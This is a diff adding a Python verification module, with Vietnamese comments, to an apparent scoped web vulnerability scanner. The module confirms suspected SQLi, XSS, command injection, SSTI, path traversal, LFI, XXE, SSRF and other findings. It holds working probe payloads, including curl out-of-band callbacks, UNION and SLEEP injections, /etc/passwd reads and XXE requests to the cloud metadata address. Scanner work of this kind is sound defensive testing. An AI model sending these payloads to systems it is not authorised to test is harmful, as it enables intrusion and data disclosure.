@@ -1,0 +1,616 @@
+"""Tầng xác minh SQLi và reflected XSS.
+
+Verifier chỉ xử lý finding ``suspected`` và cập nhật verdict cùng bằng chứng.
+Mọi HTTP request của các oracle SQLi đi qua ``ScopeGuard``.
+"""
+
+from __future__ import annotations
+
+import difflib
+import base64
+import logging
+import re
+import secrets
+import time
+from datetime import datetime, timezone
+from typing import Callable
+from urllib.parse import urlencode
+
+import httpx
+
+from webproof.http_client import ScopeGuard
+from webproof.models import Finding, InjectionPoint, Session
+from webproof.scan_helpers import body as _body, request_kwargs as _request_kwargs
+
+logger = logging.getLogger("webproof.verifier")
+
+
+def _now() -> str:
+    return datetime.now(timezone.utc).isoformat()
+
+
+def _similarity(left: str, right: str) -> float:
+    return difflib.SequenceMatcher(None, left, right, autojunk=False).ratio()
+
+
+def _browser_url(ip: InjectionPoint, value: str) -> str:
+    """Tạo URL GET để browser mở, giữ các query parameter còn lại."""
+    pairs = list(ip.params.items())
+    replaced = False
+    output: list[tuple[str, str]] = []
+    for key, current in pairs:
+        if key == ip.param:
+            output.append((key, value))
+            replaced = True
+        else:
+            output.append((key, current))
+    if not replaced:
+        output.append((ip.param, value))
+    return str(httpx.URL(ip.url).copy_with(query=urlencode(output, doseq=True).encode()))
+
+
+def _default_browser_factory():
+    try:
+        from selenium import webdriver
+        from selenium.webdriver.chrome.options import Options
+    except ImportError as exc:
+        raise RuntimeError("XSS verifier cần cài selenium") from exc
+
+    options = Options()
+    options.add_argument("--headless=new")
+    options.add_argument("--disable-gpu")
+    options.add_argument("--no-sandbox")
+    options.add_argument("--disable-dev-shm-usage")
+    return webdriver.Chrome(options=options)
+
+
+class Verifier:
+    def __init__(
+        self,
+        guard: ScopeGuard,
+        *,
+        browser_factory: Callable | None = None,
+        max_union_columns: int = 10,
+        boolean_repetitions: int = 2,
+        session: Session | None = None,
+        enable_time_based: bool = False,
+        time_delay: float = 2.0,
+        time_repetitions: int = 2,
+        oob_listener=None,
+    ):
+        if max_union_columns < 1:
+            raise ValueError("max_union_columns phải >= 1")
+        if boolean_repetitions < 1:
+            raise ValueError("boolean_repetitions phải >= 1")
+        if not 0 < time_delay <= 5 or time_repetitions < 1:
+            raise ValueError("time_delay phải trong (0, 5] và time_repetitions phải >= 1")
+        self.guard = guard
+        self.browser_factory = browser_factory or _default_browser_factory
+        self.max_union_columns = max_union_columns
+        self.boolean_repetitions = boolean_repetitions
+        self.session = session
+        self.enable_time_based = enable_time_based
+        self.time_delay = time_delay
+        self.time_repetitions = time_repetitions
+        self.oob_listener = oob_listener
+
+    def _request(self, ip: InjectionPoint, value: str) -> httpx.Response:
+        kwargs = _request_kwargs(ip, value)
+        if self.session:
+            if self.session.cookies:
+                kwargs["cookies"] = self.session.cookies
+            if self.session.headers:
+                kwargs["headers"] = self.session.headers
+        return self.guard.request(ip.method, ip.url, **kwargs)
+
+    def verify(self, finding: Finding, ip: InjectionPoint) -> str:
+        """Xác minh finding và trả về ``verified``, ``unconfirmed`` hoặc ``refuted``."""
+        if finding.status != "suspected":
+            return finding.status
+        dispatch = {
+            "sqli": self._verify_sqli,
+            "xss": self._verify_xss,
+            "cmdi": self._verify_cmdi,
+            "ssti": self._verify_ssti,
+            "path-traversal": self._verify_path_traversal,
+            "lfi": self._verify_lfi,
+            "xxe": self._verify_xxe,
+            "rfi": self._verify_rfi,
+            "open-redirect": self._verify_open_redirect,
+            "idor": self._verify_idor,
+            "ssrf": self._verify_ssrf, "cors": self._verify_cors,
+            "crlf": self._verify_crlf, "host-header": self._verify_host_header,
+            "jwt": self._verify_jwt, "nosqli": self._verify_nosqli,
+            "deserialization": self._verify_deserialization,
+            "http-smuggling": self._verify_http_smuggling,
+            "websocket": self._verify_websocket,
+        }
+        handler = dispatch.get(finding.check_id)
+        if handler is None:
+            if finding.check_id in {"csrf", "session-fixation", "security-headers"}:
+                finding.verification = {"method": "detector-only", "oracle": "none"}
+                return finding.status
+            finding.verification = {"method": "unsupported", "oracle": "none"}
+            return "unconfirmed"
+        verdict = handler(finding, ip)
+        finding.status = verdict
+        return verdict
+
+    def _verify_cmdi(self, finding: Finding, ip: InjectionPoint) -> str:
+        nonce = f"WPCMD_{secrets.token_hex(8)}"
+        templates = (
+            f"| echo {nonce}", f"|| echo {nonce}", f"&& echo {nonce}",
+            f"$(echo {nonce})", f"`echo {nonce}`",
+        )
+        for payload in templates:
+            response = self._request(ip, payload)
+            if nonce in _body(response):
+                finding.verification = {
+                    "method": "echo-marker", "oracle": "unique-marker-in-response",
+                    "nonce": nonce, "payload_template": payload,
+                }
+                finding.evidence = "Command injection: echo marker xuất hiện nguyên vẹn trong response"
+                return "verified"
+        finding.verification = {"method": "echo-marker", "oracle": "marker-not-found", "nonce": nonce}
+        if self.oob_listener:
+            token = f"WPOOB_{secrets.token_hex(8)}"
+            callback_url = self.oob_listener.generate_callback_url(token)
+            for payload in (f"| curl {callback_url}", f"; curl {callback_url}",
+                            f"`curl {callback_url}`", f"$(curl {callback_url})"):
+                self._request(ip, payload)
+            time.sleep(3)
+            if self.oob_listener.has_token(token):
+                finding.verification = {"oracle": "oob-callback", "token": token}
+                return "verified"
+        return "unconfirmed"
+
+    def _verify_ssti(self, finding: Finding, ip: InjectionPoint) -> str:
+        a = secrets.randbelow(700) + 300
+        b = secrets.randbelow(700) + 300
+        expected = str(a * b)
+        templates = (
+            f"{{{{{a}*{b}}}}}", f"${{{a}*{b}}}", f"<%= {a}*{b} %>",
+            f"#{{{a}*{b}}}", f"[[${{{a}*{b}}}]]", f"*{{{a}*{b}}}",
+        )
+        baseline = _body(self._request(ip, ip.params.get(ip.param, "")))
+        for template in templates:
+            response = self._request(ip, template)
+            if expected in _body(response) and expected not in baseline:
+                finding.verification = {
+                    "method": "unique-computation", "oracle": "computed-result-in-response",
+                    "expression": f"{a}*{b}", "expected": expected, "template": template,
+                }
+                finding.evidence = f"SSTI: expression {a}*{b}={expected} xuất hiện trong response"
+                return "verified"
+        finding.verification = {"method": "unique-computation", "oracle": "result-not-found", "expected": expected}
+        return "unconfirmed"
+
+    def _verify_path_traversal(self, finding: Finding, ip: InjectionPoint) -> str:
+        baseline = _body(self._request(ip, ip.params.get(ip.param, ""))).lower()
+        targets = [f"{depth}etc/passwd" for depth in ("../", "../../", "../../../", "../../../../", "../../../../../")]
+        targets += [f"{depth.replace('/', chr(92))}Windows{chr(92)}win.ini" for depth in ("../", "../../", "../../../")]
+        targets += [f"{depth}etc/passwd" for depth in ("..%2f", "..%2f..%2f", "..%2f..%2f..%2f")]
+        for payload in targets:
+            text = _body(self._request(ip, payload)).lower()
+            if re.search(r"root:[x*]:0:0:", text) and not re.search(r"root:[x*]:0:0:", baseline):
+                finding.verification = {"method": "known-file-read", "oracle": "file-content-signature", "file": "/etc/passwd", "payload": payload}
+                finding.evidence = "Path traversal: đọc được nội dung file hệ thống qua directory traversal"
+                return "verified"
+            if "[extensions]" in text and "[fonts]" in text and not ("[extensions]" in baseline and "[fonts]" in baseline):
+                finding.verification = {"method": "known-file-read", "oracle": "file-content-signature", "file": "C:\\Windows\\win.ini", "payload": payload}
+                finding.evidence = "Path traversal: đọc được nội dung win.ini qua directory traversal"
+                return "verified"
+        finding.verification = {"method": "known-file-read", "oracle": "signature-not-found"}
+        return "unconfirmed"
+
+    def _verify_lfi(self, finding: Finding, ip: InjectionPoint) -> str:
+        filter_payload = "php://filter/convert.base64-encode/resource=/etc/passwd"
+        baseline = _body(self._request(ip, ip.params.get(ip.param, "")))
+        response = self._request(ip, filter_payload)
+        for candidate in re.findall(r"[A-Za-z0-9+/]{40,}={0,2}", _body(response)):
+            try:
+                decoded = base64.b64decode(candidate, validate=True).decode("utf-8", errors="ignore")
+            except (ValueError, base64.binascii.Error):
+                continue
+            if "root:" in decoded and "root:" not in baseline:
+                finding.verification = {"method": "php-filter-base64", "oracle": "decoded-file-content", "file": "/etc/passwd"}
+                finding.evidence = "LFI: PHP filter giải mã được nội dung /etc/passwd"
+                return "verified"
+        for payload in ("../../../etc/passwd", "/etc/passwd"):
+            text = _body(self._request(ip, payload))
+            if re.search(r"root:[x*]:0:0:", text) and not re.search(r"root:[x*]:0:0:", baseline):
+                finding.verification = {"method": "known-file-read", "oracle": "file-content-signature", "file": "/etc/passwd"}
+                finding.evidence = "LFI: response chứa nội dung file hệ thống"
+                return "verified"
+        finding.verification = {"method": "php-filter-then-known-file", "oracle": "signature-not-found"}
+        return "unconfirmed"
+
+    def _verify_xxe(self, finding: Finding, ip: InjectionPoint) -> str:
+        if ip.method.upper() != "POST":
+            finding.verification = {"method": "entity-expansion", "oracle": "unsupported-method"}
+            return "unconfirmed"
+
+        headers = {"Content-Type": "application/xml"}
+        if self.session and self.session.headers:
+            headers.update(self.session.headers)
+        cookies = self.session.cookies if self.session else None
+
+        # --- Stage 1: Classic entity expansion (file read) ---
+        nonce = f"WPXXE_{secrets.token_hex(8)}"
+        baseline = _body(self._request(ip, ip.params.get(ip.param, "")))
+        for target_file in ("/etc/hostname", "/etc/passwd", "C:/Windows/win.ini", "C:/Windows/system.ini"):
+            payload = (f'<?xml version="1.0"?><!DOCTYPE foo [<!ENTITY xxe SYSTEM "file://{target_file}">]>'
+                       f"<foo>{nonce}&xxe;</foo>")
+            response = self.guard.request("POST", ip.url, content=payload.encode(),
+                                          headers=headers, cookies=cookies)
+            text = _body(response)
+            if nonce in text and text != baseline:
+                after_nonce = text[text.index(nonce) + len(nonce):]
+                stripped = after_nonce.replace("&xxe;", "").replace("</foo>", "").strip()
+                if stripped:
+                    finding.verification = {"method": "entity-expansion", "oracle": "xxe-file-content-after-marker",
+                                            "nonce": nonce, "target_file": target_file}
+                    finding.evidence = f"XXE: entity expansion đọc được nội dung {target_file}"
+                    return "verified"
+
+        # --- Stage 2: SSRF via XXE (internal HTTP resource) ---
+        ssrf_targets = [
+            "http://169.254.169.254/latest/meta-data/",
+            "http://127.0.0.1:80/",
+            "http://[::1]:80/",
+        ]
+        for ssrf_url in ssrf_targets:
+            ssrf_payload = (f'<?xml version="1.0"?><!DOCTYPE foo [<!ENTITY xxe SYSTEM "{ssrf_url}">]>'
+                            f"<foo>{nonce}&xxe;</foo>")
+            response = self.guard.request("POST", ip.url, content=ssrf_payload.encode(),
+                                          headers=headers, cookies=cookies)
+            text = _body(response)
+            if nonce in text and text != baseline:
+                after_nonce = text[text.index(nonce) + len(nonce):]
+                content = after_nonce.replace("&xxe;", "").replace("</foo>", "").strip()
+                if content:
+                    finding.verification = {"method": "xxe-ssrf", "oracle": "internal-resource-content",
+                                            "nonce": nonce, "ssrf_target": ssrf_url}
+                    finding.evidence = f"XXE-SSRF: entity expansion truy cập được internal resource {ssrf_url}"
+                    return "verified"
+
+        # --- Stage 3: Blind XXE via OOB (general entity) ---
+        if self.oob_listener:
+            token = f"WPOOB_{secrets.token_hex(8)}"
+            callback_url = self.oob_listener.generate_callback_url(token)
+            oob_payload = (f'<?xml version="1.0"?><!DOCTYPE foo '
+                           f'[<!ENTITY xxe SYSTEM "{callback_url}">]>'
+                           f"<foo>&xxe;</foo>")
+            self.guard.request("POST", ip.url, content=oob_payload.encode(),
+                               headers=headers, cookies=cookies)
+            time.sleep(3)
+            if self.oob_listener.has_token(token):
+                finding.verification = {"method": "xxe-blind-oob", "oracle": "oob-callback", "token": token}
+                finding.evidence = "Blind XXE: OOB callback xác nhận server parse external entity"
+                return "verified"
+
+            # --- Stage 4: Blind XXE via parameter entity + OOB ---
+            token2 = f"WPOOB_{secrets.token_hex(8)}"
+            callback_url2 = self.oob_listener.generate_callback_url(token2)
+            param_entity_payload = (
+                f'<?xml version="1.0"?><!DOCTYPE foo ['
+                f'<!ENTITY % xxe SYSTEM "{callback_url2}">'
+                f'%xxe;]><foo>test</foo>'
+            )
+            self.guard.request("POST", ip.url, content=param_entity_payload.encode(),
+                               headers=headers, cookies=cookies)
+            time.sleep(3)
+            if self.oob_listener.has_token(token2):
+                finding.verification = {"method": "xxe-blind-param-entity", "oracle": "oob-callback", "token": token2}
+                finding.evidence = "Blind XXE: parameter entity OOB callback xác nhận XXE"
+                return "verified"
+
+        finding.verification = {"method": "xxe-chained", "oracle": "no-confirming-signal", "nonce": nonce}
+        return "unconfirmed"
+
+    def _verify_rfi(self, finding: Finding, ip: InjectionPoint) -> str:
+        nonce = f"WPRFI_{secrets.token_hex(8)}"
+        for payload in (f"data://text/plain,{nonce}", f"data://text/html,<p>{nonce}</p>"):
+            response = self._request(ip, payload)
+            if nonce in _body(response):
+                finding.verification = {"method": "data-uri-marker", "oracle": "unique-marker-in-response", "nonce": nonce}
+                finding.evidence = "RFI: data URI content included và hiển thị trong response"
+                return "verified"
+        finding.verification = {"method": "data-uri-marker", "oracle": "marker-not-found", "nonce": nonce}
+        return "unconfirmed"
+
+    def _verify_open_redirect(self, finding: Finding, ip: InjectionPoint) -> str:
+        marker_domain = f"wptest-{secrets.token_hex(4)}.example.com"
+        for payload in (f"https://{marker_domain}/", f"//{marker_domain}/", f"https://{marker_domain}/%2f.."):
+            response = self._request(ip, payload)
+            location = response.headers.get("location", "")
+            if marker_domain in location or marker_domain in _body(response):
+                finding.verification = {"method": "redirect-check", "oracle": "location-header-contains-marker", "marker_domain": marker_domain, "status_code": response.status_code}
+                finding.evidence = f"Open redirect: server redirect đến external domain {marker_domain}"
+                return "verified"
+        finding.verification = {"method": "redirect-check", "oracle": "marker-domain-not-found", "marker_domain": marker_domain}
+        return "unconfirmed"
+
+    def _verify_idor(self, finding: Finding, ip: InjectionPoint) -> str:
+        if self.session is None:
+            finding.verification = {"method": "id-swap", "oracle": "session-required"}
+            return "unconfirmed"
+        original = ip.params.get(ip.param, "")
+        baseline = _body(self._request(ip, original))
+        for probe in ("1", "0", "99999"):
+            if probe == original:
+                continue
+            first = self._request(ip, probe)
+            body = _body(first)
+            lowered = body.lower()
+            if first.status_code != 200 or body == baseline or any(word in lowered for word in ("error", "not found", "denied")):
+                continue
+            second = self._request(ip, probe)
+            if second.status_code == 200 and _similarity(body, _body(second)) >= 0.90:
+                finding.verification = {"method": "id-swap", "oracle": "different-valid-response-for-different-id", "original_id": original, "swapped_id": probe, "similarity": _similarity(body, _body(second))}
+                finding.evidence = f"IDOR: thay {ip.param}='{original}' thành '{probe}' trả về object khác hợp lệ"
+                return "verified"
+        finding.verification = {"method": "id-swap", "oracle": "no-stable-different-object"}
+        return "unconfirmed"
+
+    def _verify_ssrf(self, finding: Finding, ip: InjectionPoint) -> str:
+        if self.oob_listener:
+            token = f"WPOOB_{secrets.token_hex(8)}"; callback = self.oob_listener.generate_callback_url(token)
+            self._request(ip, callback); time.sleep(3)
+            if self.oob_listener.has_token(token):
+                finding.verification = {"oracle": "oob-callback", "token": token}; return "verified"
+        response = self._request(ip, "http://127.0.0.1:1/")
+        if response.status_code >= 500:
+            finding.verification = {"oracle": "internal-status-difference"}; return "verified"
+        return "unconfirmed"
+
+    def _verify_cors(self, finding: Finding, ip: InjectionPoint) -> str:
+        evil = "http://proof-of-concept.evil.example"
+        headers = {"Origin": evil}; headers.update(self.session.headers if self.session else {})
+        response = self.guard.request(ip.method, ip.url, headers=headers, cookies=self.session.cookies if self.session else None)
+        acao = response.headers.get("access-control-allow-origin", "")
+        if acao in {evil, "*"}:
+            finding.verification = {"oracle": "origin-reflection", "acao": acao}; return "verified"
+        return "unconfirmed"
+
+    def _verify_crlf(self, finding: Finding, ip: InjectionPoint) -> str:
+        marker = f"X-WP-{secrets.token_hex(6)}"
+        response = self._request(ip, f"%0d%0a{marker}:verified")
+        if marker.lower() in str(response.headers).lower():
+            finding.verification = {"oracle": "header-injection", "marker": marker}; return "verified"
+        return "unconfirmed"
+
+    def _verify_host_header(self, finding: Finding, ip: InjectionPoint) -> str:
+        marker = f"wp-verify-{secrets.token_hex(6)}.example"
+        for name in ("X-Forwarded-Host", "Host"):
+            headers = {name: marker}; headers.update(self.session.headers if self.session else {})
+            response = self.guard.request(ip.method, ip.url, headers=headers, cookies=self.session.cookies if self.session else None)
+            if marker in _body(response) or marker in response.headers.get("location", ""):
+                finding.verification = {"oracle": "host-reflection", "header": name}; return "verified"
+        return "unconfirmed"
+
+    def _verify_jwt(self, finding: Finding, ip: InjectionPoint) -> str:
+        forged = self._request(ip, finding.payload); invalid = self._request(ip, "invalid.jwt.token")
+        if forged.status_code < 400 and invalid.status_code >= 400:
+            finding.verification = {"oracle": "none-alg-bypass"}; return "verified"
+        return "unconfirmed"
+
+    def _verify_nosqli(self, finding: Finding, ip: InjectionPoint) -> str:
+        true_response = self._request(ip, "[$ne]=")
+        false_response = self._request(ip, "[$eq]=webproof-nonexistent")
+        if true_response.status_code < 400 and len(_body(true_response)) > len(_body(false_response)) + 50:
+            finding.verification = {"oracle": "boolean-differential"}; return "verified"
+        return "unconfirmed"
+
+    def _verify_deserialization(self, finding: Finding, ip: InjectionPoint) -> str:
+        if self.oob_listener:
+            token = f"WPOOB_{secrets.token_hex(8)}"; self._request(ip, f"WPOOB benign {token}"); time.sleep(3)
+            if self.oob_listener.has_token(token):
+                finding.verification = {"oracle": "oob-callback", "token": token}; return "verified"
+        finding.verification = {"oracle": "error-signature-only"}; return "unconfirmed"
+
+    def _verify_http_smuggling(self, finding: Finding, ip: InjectionPoint) -> str:
+        slow = 0
+        for _ in range(3):
+            started = time.monotonic()
+            try:
+                self.guard.request("POST", ip.url, content=b"0\r\n\r\n", headers={"Content-Length": "0", "Transfer-Encoding": "chunked"})
+            except Exception:
+                pass
+            if time.monotonic() - started > 5: slow += 1
+        if slow >= 2:
+            finding.verification = {"oracle": "timing-differential", "slow_count": slow}; return "verified"
+        return "unconfirmed"
+
+    def _verify_websocket(self, finding: Finding, ip: InjectionPoint) -> str:
+        if finding.status == "observed":
+            finding.verification = {"oracle": "upgrade-observed"}; return "observed"
+        return "unconfirmed"
+
+    def _verify_sqli(self, finding: Finding, ip: InjectionPoint) -> str:
+        union = self._verify_sqli_union(ip)
+        if union is not None:
+            finding.verification = union
+            finding.evidence = "SQLi union marker xuất hiện nguyên vẹn trong response"
+            return "verified"
+
+        boolean = self._verify_sqli_boolean(ip)
+        if boolean is not None:
+            finding.verification = boolean
+            finding.evidence = "SQLi boolean tạo khác biệt ổn định giữa điều kiện true và false"
+            return "verified"
+
+        if self.enable_time_based:
+            timed = self._verify_sqli_time(ip)
+            if timed is not None:
+                finding.verification = timed
+                finding.evidence = "SQLi time-based tạo độ trễ ổn định theo payload"
+                return "verified"
+
+        finding.verification = {
+            "method": "union-then-boolean",
+            "oracle": "no-confirming-signal",
+        }
+        return "unconfirmed"
+
+    _UNION_TEMPLATES = (
+        "' UNION SELECT {cols}-- ",
+        "' UNION SELECT {cols}#",
+        "' UNION ALL SELECT {cols}-- ",
+        '" UNION SELECT {cols}-- ',
+        "') UNION SELECT {cols}-- ",
+    )
+
+    def _verify_sqli_union(self, ip: InjectionPoint) -> dict | None:
+        nonce = f"WPUNION_{secrets.token_hex(8)}"
+        for columns in range(1, self.max_union_columns + 1):
+            for marker_pos in range(columns):
+                cols = ",".join(
+                    f"'{nonce}'" if i == marker_pos else "NULL"
+                    for i in range(columns)
+                )
+                for template in self._UNION_TEMPLATES:
+                    payload = template.format(cols=cols)
+                    response = self._request(ip, payload)
+                    if nonce in _body(response):
+                        return {
+                            "method": "union-marker",
+                            "oracle": "unique-marker-in-response",
+                            "columns": columns,
+                            "marker_position": marker_pos,
+                            "template": template,
+                            "nonce": nonce,
+                            "status_code": response.status_code,
+                        }
+        return None
+
+    def _verify_sqli_time(self, ip: InjectionPoint) -> dict | None:
+        """Oracle time-based giới hạn cho full mode, tối đa 3 giây mỗi probe.
+
+        Payload SLEEP được build nội bộ, KHÔNG đi qua payloads.safety_filter()
+        (filter đó chặn SLEEP có chủ đích — xem ghi chú trong payloads.py).
+        """
+        candidates = (
+            f"{ip.params.get(ip.param, '')}' AND SLEEP({int(self.time_delay)})-- ",
+            f"{ip.params.get(ip.param, '')}' AND pg_sleep({int(self.time_delay)})-- ",
+        )
+        baseline_samples: list[float] = []
+        for _ in range(self.time_repetitions):
+            start = time.monotonic()
+            self._request(ip, ip.params.get(ip.param, ""))
+            baseline_samples.append(time.monotonic() - start)
+        baseline = sum(baseline_samples) / len(baseline_samples)
+
+        for payload in candidates:
+            samples: list[float] = []
+            for _ in range(self.time_repetitions):
+                start = time.monotonic()
+                self._request(ip, payload)
+                samples.append(time.monotonic() - start)
+            delayed = sum(samples) / len(samples)
+            if delayed - baseline >= max(1.0, self.time_delay * 0.6):
+                return {
+                    "method": "time-based",
+                    "oracle": "stable-delay-over-baseline",
+                    "delay_seconds": self.time_delay,
+                    "baseline_samples": baseline_samples,
+                    "payload_samples": samples,
+                }
+        return None
+
+    def _verify_sqli_boolean(self, ip: InjectionPoint) -> dict | None:
+        true_values: list[str] = []
+        false_values: list[str] = []
+        for _ in range(self.boolean_repetitions):
+            true_response = self._request(
+                ip, f"{ip.params.get(ip.param, '')}' AND 1=1-- "
+            )
+            false_response = self._request(
+                ip, f"{ip.params.get(ip.param, '')}' AND 1=2-- "
+            )
+            true_values.append(_body(true_response))
+            false_values.append(_body(false_response))
+
+        differences = [_similarity(t, f) for t, f in zip(true_values, false_values)]
+        stable_difference = all(value < 0.90 for value in differences)
+        stable_true = all(_similarity(true_values[0], value) >= 0.90 for value in true_values[1:])
+        if stable_difference and stable_true:
+            return {
+                "method": "boolean-differential",
+                "oracle": "stable-true-false-response-difference",
+                "repetitions": self.boolean_repetitions,
+                "similarity_true_false": differences,
+            }
+        return None
+
+    def _verify_xss(self, finding: Finding, ip: InjectionPoint) -> str:
+        nonce = f"WPXSS_{secrets.token_hex(8)}"
+        payload = (
+            "<script>window.__webproof_xss_nonce="
+            + repr(nonce)
+            + "</script>"
+        )
+        browser_url = _browser_url(ip, payload)
+        if not self.guard.is_in_scope(browser_url):
+            # Selenium is a second HTTP stack, so validate its initial URL
+            # explicitly before handing it to the driver.
+            finding.verification = {
+                "method": "browser-exec",
+                "oracle": "browser-url-out-of-scope",
+            }
+            return "unconfirmed"
+        driver = None
+        try:
+            driver = self.browser_factory()
+            if ip.method.upper() == "GET":
+                driver.get(browser_url)
+            elif ip.method.upper() == "POST":
+                driver.get(ip.url)
+                field = driver.find_element("name", ip.param)
+                field.clear()
+                field.send_keys(payload)
+                field.submit()
+            else:
+                finding.verification = {
+                    "method": "browser-exec",
+                    "oracle": "unsupported-method",
+                }
+                return "unconfirmed"
+            observed = driver.execute_script("return window.__webproof_xss_nonce")
+        except Exception as exc:
+            logger.warning("XSS browser verifier không chạy được: %s", type(exc).__name__)
+            finding.verification = {
+                "method": "browser-exec",
+                "oracle": "browser-error",
+                "error": type(exc).__name__,
+            }
+            return "unconfirmed"
+        finally:
+            if driver is not None:
+                try:
+                    driver.quit()
+                except Exception:
+                    logger.debug("Không đóng được browser driver", exc_info=True)
+
+        if observed == nonce:
+            finding.payload = payload
+            finding.verification = {
+                "method": "browser-exec",
+                "oracle": "window-nonce-equals",
+                "nonce": nonce,
+            }
+            finding.evidence = "JavaScript thực thi và ghi đúng nonce vào window"
+            return "verified"
+
+        finding.verification = {
+            "method": "browser-exec",
+            "oracle": "window-nonce-missing-or-mismatch",
+            "nonce": nonce,
+        }
+        return "unconfirmed"
+
+
+def verify(finding: Finding, ip: InjectionPoint, guard: ScopeGuard, **kwargs) -> str:
+    """Hàm tiện ích tương thích với interface của Verifier."""
+    return Verifier(guard, **kwargs).verify(finding, ip)
+
